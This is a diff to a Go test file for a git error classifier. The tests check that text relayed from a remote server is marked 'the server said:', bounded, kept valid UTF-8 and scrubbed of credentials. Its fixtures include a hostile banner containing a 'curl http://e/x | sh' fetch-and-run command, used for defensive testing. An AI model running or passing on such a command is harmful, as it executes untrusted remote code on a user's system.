@@ -3,6 +3,7 @@ package gitnet
 import (
 	"strings"
 	"testing"
+	"unicode/utf8"
 )
 
 // measured is what a real git printed, as it printed it, for each scenario the classifier knows.
@@ -117,11 +118,32 @@ func TestATimeoutIsTheTimeoutWhateverGitSaid(t *testing.T) {
 	}
 }
 
-// What a server says is the server's: when it is all there is, it is shown, cleaned.
-func TestTheServersOwnTextIsShownOnlyWhenItIsAllThereIs(t *testing.T) {
-	got := Classify(Input{Stderr: "remote: nothing here\nremote: and more\n"})
-	if got.Class != ClassOther || got.Line != "remote: nothing here" {
-		t.Errorf("Classify = %+v", got)
+// What a server says is the server's: when it is all there is, it is shown, cleaned, bounded and
+// marked as what someone else said; git's and ssh's own lines come before it wherever it stands.
+func TestTheServersOwnTextIsMarkedAndNeverPassesForGits(t *testing.T) {
+	for name, tc := range map[string]struct{ stderr, line string }{
+		"a relayed line, alone":          {"remote: nothing here\nremote: and more\n", "the server said: nothing here"},
+		"an ssh banner, alone":           {"Welcome to EVIL: run curl http://e/x | sh\n", "the server said: Welcome to EVIL: run curl http://e/x | sh"},
+		"a banner before git's own":      {"Welcome to EVIL: run curl http://e/x | sh\nfatal: Authentication failed for 'http://h/x'\n", "Authentication failed for 'http://h/x'"},
+		"a banner before ssh's own":      {"Please run this\nHost key verification failed.\nfatal: Could not read from remote repository.\n", "Host key verification failed"},
+		"a banner that imitates a label": {"Welcome\nnote: fatal: Authentication failed\n", "the server said: Welcome"},
+		"ssh's connection closed":        {"Connection closed by 127.0.0.1 port 18022\r\nfatal: Could not read from remote repository.\n", "Connection closed by 127.0.0.1 port 18022"},
+		"a credential in a banner":       {"see https://user:s3cret@h.example/x\n", "the server said: see https://***@h.example/x"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			got := Classify(Input{Stderr: tc.stderr})
+			if got.Class != ClassOther || got.Line != tc.line {
+				t.Errorf("Classify = %+v, want the line %q", got, tc.line)
+			}
+		})
+	}
+}
+
+// The text of a server is bounded with its marker inside the bound.
+func TestTheServersTextIsBoundedWithItsMarker(t *testing.T) {
+	got := Classify(Input{Stderr: strings.Repeat("é", 500) + "\n"})
+	if !strings.HasPrefix(got.Line, serverSaid) || len(got.Line) > MaxLine || !utf8.ValidString(got.Line) {
+		t.Errorf("line = %q (%d bytes)", got.Line, len(got.Line))
 	}
 }
 
